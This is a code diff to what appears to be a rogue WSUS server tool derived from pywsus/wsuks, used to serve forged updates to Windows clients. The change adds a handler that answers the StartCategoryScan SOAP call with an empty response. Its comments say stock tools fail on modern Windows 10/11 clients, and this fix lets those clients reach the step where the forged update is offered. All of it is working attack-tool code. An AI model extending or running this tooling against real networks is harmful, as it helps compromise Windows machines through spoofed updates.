@@ -193,6 +193,7 @@ class WSUSUpdateHandler:
         self.get_extended_update_info_xml = ''
         self.report_event_batch_xml      = ''
         self.get_authorization_cookie_xml = ''
+        self.start_category_scan_xml     = ''
 
         # Two IDs each: parent "Install" update + child "Bundle" update
         self.revision_ids   = [randint(900000, 999999), randint(900000, 999999)]
@@ -287,6 +288,13 @@ class WSUSUpdateHandler:
                 self.get_authorization_cookie_xml = f.read().format(
                     cookie=self.get_cookie())
                 f.close()
+
+            # StartCategoryScan: static empty response (no format placeholders).
+            # Stock pywsus/wsuks omit this; modern clients that issue it abort
+            # before SyncUpdates when it goes unanswered.
+            with open(f'{path}/resources/start-category-scan.xml', 'r') as f:
+                self.start_category_scan_xml = f.read()
+                f.close()
         except Exception as err:
             _console.print(f"[bold red][ERROR][/] Loading XML resources: {err}")
             sys.exit(1)
@@ -346,6 +354,7 @@ _STYLE = {
     "GetCookie":              "bright_magenta",
     "GetAuthorizationCookie": "dim",
     "RegisterComputer":       "bright_white",
+    "StartCategoryScan":      "bright_green",
     "SyncUpdates":            "bright_green",
     "GetExtendedUpdateInfo":  "bright_yellow",
     "ReportEventBatch":       "bright_blue",
@@ -515,6 +524,16 @@ class WSUSBaseServer(BaseHTTPRequestHandler):
             title = update_handler.title_for_ip(ip)
             detail = f"{os_desc}  build {os_build}  arch {arch}  ->  KB{update_handler.kb_number}"
             _log(0, ip, "RegisterComputer", detail, direction="request")
+
+        elif soap_action == '"http://www.microsoft.com/SoftwareDistribution/Server/ClientWebService/StartCategoryScan"':
+            # https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wusp/2c4e036f-9818-4138-9f43-3c0bd1730da5
+            # Modern Win10/11 clients issue this before SyncUpdates. Stock pywsus/wsuks
+            # don't answer it, so the client aborts the scan. We return an empty
+            # StartCategoryScanResponse (no preferred categories, none in error) so the
+            # client proceeds to SyncUpdates, where the forged update is advertised.
+            data = BeautifulSoup(update_handler.start_category_scan_xml, "xml")
+            _log(0, ip, "StartCategoryScan",
+                 "-> empty (proceed to SyncUpdates)", direction="request")
 
         elif soap_action == '"http://www.microsoft.com/SoftwareDistribution/Server/ClientWebService/SyncUpdates"':
             # https://docs.microsoft.com/en-us/openspecs/windows_protocols/ms-wusp/6b654980-ae63-4b0d-9fae-2abb516af894
